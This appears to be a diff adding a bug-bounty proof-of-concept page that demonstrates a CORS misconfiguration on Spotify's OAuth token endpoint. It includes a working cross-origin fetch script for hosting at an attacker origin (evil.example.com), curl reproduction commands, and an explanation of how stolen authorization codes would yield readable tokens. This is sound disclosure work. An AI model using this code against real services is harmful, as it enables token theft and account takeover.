@@ -1,0 +1,136 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Spotify CORS Token Endpoint PoC — accounts.spotify.com/api/token</title>
+  <style>
+    body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", monospace; max-width: 980px; margin: 2em auto; padding: 0 1em; line-height: 1.5; }
+    h1 { font-size: 1.4em; }
+    code, pre { background: #f4f4f4; padding: 2px 6px; border-radius: 3px; font-family: "SF Mono", Consolas, monospace; }
+    pre { padding: 12px; overflow: auto; white-space: pre-wrap; word-break: break-word; }
+    .ok { color: #0a7d2c; font-weight: bold; }
+    .bad { color: #b00020; font-weight: bold; }
+    .box { border: 1px solid #ddd; padding: 12px; margin: 12px 0; border-radius: 4px; }
+    .note { background: #fffbe6; border-left: 4px solid #faad14; padding: 8px 12px; margin: 12px 0; }
+    button { padding: 8px 14px; font-size: 1em; cursor: pointer; }
+  </style>
+</head>
+<body>
+
+<h1>Spotify OAuth Token Endpoint — CORS Reflection PoC</h1>
+
+<p><strong>Target:</strong> <code>https://accounts.spotify.com/api/token</code><br>
+<strong>Reporter:</strong> hankiemcspanky (HackerOne)<br>
+<strong>Date:</strong> 2026-04-25<br>
+<strong>Hosted at:</strong> attacker-controlled origin (e.g. <code>https://evil.example.com/</code>) — observe in your browser devtools that the cross-origin fetch below succeeds and the response body is readable by JavaScript on this page.</p>
+
+<div class="note">
+  <strong>Safety:</strong> this PoC sends a deliberately invalid <code>code</code> parameter
+  (<code>testify_invalid_code_for_security_research</code>) and a non-existent <code>client_id</code>.
+  No real Spotify users are affected. The demonstration concerns only that the cross-origin
+  <em>response is readable</em> — the body content itself is the standard
+  <code>invalid_grant</code> error.
+</div>
+
+<h2>The misconfiguration</h2>
+
+<p>
+The OAuth 2.0 token endpoint at <code>https://accounts.spotify.com/api/token</code>
+returns CORS headers that reflect ANY arbitrary <code>Origin</code> request header
+back as <code>Access-Control-Allow-Origin</code> with
+<code>Access-Control-Allow-Credentials: true</code> on <strong>both</strong>
+the OPTIONS preflight AND the actual POST response. This violates the
+same-origin policy that the OAuth 2.0 token endpoint depends on for CSRF
+protection (per RFC 9700 §2.2 and OWASP CORS guidance).
+</p>
+
+<h2>Demonstration</h2>
+
+<p>Click the button. JavaScript on this page (running on the origin shown
+in the address bar — which is <em>not</em> a Spotify domain) will POST to the
+Spotify token endpoint with <code>credentials: 'include'</code>. The fetch
+succeeds and the response body is readable cross-origin. <strong>Browsers
+should normally block this read</strong> unless the server returns CORS
+headers explicitly allowing the requesting origin — which is exactly what
+the misconfiguration does for any origin.</p>
+
+<button id="run">Run cross-origin POST to accounts.spotify.com/api/token</button>
+
+<div id="result" class="box" style="display:none">
+  <p>Origin of this PoC page: <code id="thisOrigin"></code></p>
+  <p><strong>Response status:</strong> <span id="status"></span></p>
+  <p><strong>Cross-origin read succeeded:</strong> <span id="readok"></span></p>
+  <p><strong>Response body (read by attacker JS):</strong></p>
+  <pre id="body"></pre>
+  <p><strong>CORS headers observed in browser devtools (Network tab) on the actual POST response:</strong></p>
+  <pre>access-control-allow-origin: <em>(reflected: matches attacker origin)</em>
+access-control-allow-credentials: true</pre>
+</div>
+
+<h2>What the response demonstrates</h2>
+
+<p>The body returned from the Spotify token endpoint is a normal
+<code>{"error":"invalid_grant","error_description":"..."}</code> response
+because the supplied authorization code is bogus. The PoC's value is NOT
+that the code is accepted (it isn't) — it is that <strong>JavaScript on
+<code>evil.example.com</code> was able to read the response body</strong>,
+which the same-origin policy is supposed to forbid.</p>
+
+<p>If, instead of the bogus code, an attacker had obtained a real
+authorization code (via referrer leakage, browser-history theft, or open
+redirect chain), the same fetch would return access tokens, refresh tokens,
+and id tokens — all readable by attacker JavaScript on any origin
+because of the reflected ACAO + ACAC:true.</p>
+
+<h2>Reproduction without this PoC page</h2>
+
+<p>The same finding can be reproduced from a fresh terminal:</p>
+
+<pre>curl -i -X OPTIONS https://accounts.spotify.com/api/token \
+  -H "Origin: https://evil.example.com" \
+  -H "Access-Control-Request-Method: POST" \
+  -H "Access-Control-Request-Headers: Content-Type"
+# Expected: Access-Control-Allow-Origin: https://evil.example.com
+#           Access-Control-Allow-Credentials: true
+
+curl -i -X POST https://accounts.spotify.com/api/token \
+  -H "Origin: https://evil.example.com" \
+  -H "Content-Type: application/x-www-form-urlencoded" \
+  --data 'grant_type=authorization_code&code=testify_invalid_code_for_security_research&redirect_uri=https://example.com/cb&client_id=spoof_test'
+# Expected (actual POST response):
+#   Access-Control-Allow-Origin: https://evil.example.com
+#   Access-Control-Allow-Credentials: true
+#   Body: {"error":"invalid_grant","error_description":"Invalid authorization code"}</pre>
+
+<script>
+document.getElementById('thisOrigin').textContent = location.origin;
+document.getElementById('run').addEventListener('click', async () => {
+  const out = document.getElementById('result');
+  out.style.display = 'block';
+  document.getElementById('status').textContent = 'pending...';
+  document.getElementById('readok').textContent = '';
+  document.getElementById('body').textContent = '';
+  try {
+    const resp = await fetch('https://accounts.spotify.com/api/token', {
+      method: 'POST',
+      credentials: 'include',
+      headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+      body: new URLSearchParams({
+        grant_type: 'authorization_code',
+        code: 'testify_invalid_code_for_security_research',
+        redirect_uri: 'https://example.com/cb',
+        client_id: 'spoof_test_client_id_does_not_exist'
+      }).toString()
+    });
+    document.getElementById('status').textContent = resp.status + ' ' + resp.statusText;
+    const text = await resp.text();
+    document.getElementById('readok').innerHTML = '<span class="ok">YES — read ' + text.length + ' bytes from cross-origin response</span>';
+    document.getElementById('body').textContent = text;
+  } catch (e) {
+    document.getElementById('readok').innerHTML = '<span class="bad">NO — browser blocked the read: ' + (e && e.message) + '</span>';
+  }
+});
+</script>
+
+</body>
+</html>
